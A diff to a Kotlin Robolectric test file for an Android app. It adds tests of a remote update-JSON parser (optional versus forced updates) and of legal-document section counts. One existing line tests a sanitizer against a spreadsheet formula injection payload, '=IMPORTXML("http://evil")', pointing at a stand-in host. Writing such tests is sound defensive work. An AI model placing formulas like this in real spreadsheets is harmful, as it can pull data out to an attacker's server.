@@ -187,5 +187,20 @@ class ExampleRobolectricTest {
         assertEquals("'=IMPORTXML(\"http://evil\")", com.example.utils.SupportAndFeedbackUtils.sanitizeForSheetCell("=IMPORTXML(\"http://evil\")"))
         assertTrue(com.example.utils.SupportAndFeedbackUtils.isRepetitiveGibberish("aaaaaaaaaaaa"))
         assertEquals("https://maulik-solanki.vercel.app", com.example.utils.SupportAndFeedbackUtils.PORTFOLIO_URL)
+
+        // Verify AppUpdateAndLegalUtils remote update JSON parser (Optional "Not Now" vs Forced Update) & Legal docs
+        val optionalUpdate = com.example.utils.AppUpdateAndLegalUtils.parseUpdateJsonPayload(
+            """{"latestVersionCode":3,"latestVersionName":"1.2.0","forceUpdate":false,"releaseTitle":"Kutub v1.2.0","releaseNotes":"New features","downloadUrl":"https://maulik-solanki.vercel.app"}"""
+        )
+        assertTrue(optionalUpdate != null && optionalUpdate.isUpdateAvailable && !optionalUpdate.forceUpdate)
+        assertEquals("1.2.0", optionalUpdate?.latestVersionName)
+
+        val forcedUpdate = com.example.utils.AppUpdateAndLegalUtils.parseUpdateJsonPayload(
+            """{"latestVersionCode":4,"latestVersionName":"1.3.0","forceUpdate":true,"releaseTitle":"Critical Update"}"""
+        )
+        assertTrue(forcedUpdate != null && forcedUpdate.isUpdateAvailable && forcedUpdate.forceUpdate)
+        assertTrue(com.example.utils.AppUpdateAndLegalUtils.PRIVACY_POLICY_SECTIONS.size >= 5)
+        assertTrue(com.example.utils.AppUpdateAndLegalUtils.TERMS_AND_CONDITIONS_SECTIONS.size >= 5)
+        assertTrue(com.example.utils.AppUpdateAndLegalUtils.PLAY_STORE_COMPLIANCE_SECTIONS.size >= 3)
     }
 }
